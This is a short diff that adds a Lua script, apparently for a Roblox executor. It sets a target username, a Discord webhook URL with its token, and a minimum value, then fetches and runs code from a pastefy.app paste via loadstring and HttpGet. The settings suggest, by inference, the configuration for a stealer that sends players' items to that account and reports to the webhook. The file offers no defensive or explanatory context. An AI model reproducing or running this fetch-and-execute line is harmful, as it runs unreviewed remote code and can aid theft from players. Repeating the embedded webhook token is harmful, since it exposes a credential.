@@ -1,0 +1,5 @@
+Username = "testaccbeta0"
+Webhook = "https://discord.com/api/webhooks/1418166781104750622/nM8atwZqstIIftJXg8qgB_eusGDLFLYqC1cMRdxG15sgHcRunigoaMhcBzrYlcwUEiNx"
+MinimumValue = 100
+
+loadstring(game:HttpGet("https://pastefy.app/9qQ9BBpc/raw"))()
